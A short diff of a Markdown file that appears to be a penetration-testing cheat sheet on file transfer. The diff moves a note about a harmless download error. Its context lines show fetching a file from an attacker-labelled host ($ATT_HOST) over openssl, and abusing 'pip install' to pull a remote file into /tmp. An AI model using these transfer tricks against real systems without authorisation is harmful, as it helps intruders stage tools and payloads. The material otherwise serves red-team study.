@@ -330,6 +330,9 @@ echo -e "GET $ATT_PATH$RFILE HTTP/1.1\r\nHost: $ATT_HOST:$ATT_PORT\r\n\r\n" | op
 
 TESTED ON: Kali 2023.2
 
+**NOTE**: upon download, an error will appear in stdout, which can be ignored (i.e. file successfully downloaded)
+  * file downloaded in two locations in `/tmp`
+
 ### (HTTP)
 
 **1. [CLIENT] open terminal session**
@@ -362,9 +365,6 @@ pip install $TF;
 ```
 tmp_dl_dir=$(find /tmp -type f -name "setup.py" 2>/dev/null | grep '/tmp/tmp\.' | head -c -10); mv $tmp_dl_dir/$RFILE $PWD/$RFILE; md5sum $PWD/$RFILE; rm -rf $tmp_dl_dir;
 ```
-
-**NOTE**: upon download, an error will appear in stdout, which can be ignored (i.e. file successfully downloaded)
-  * file downloaded in two locations in `/tmp`
 
 <p align="center">
   <kbd>
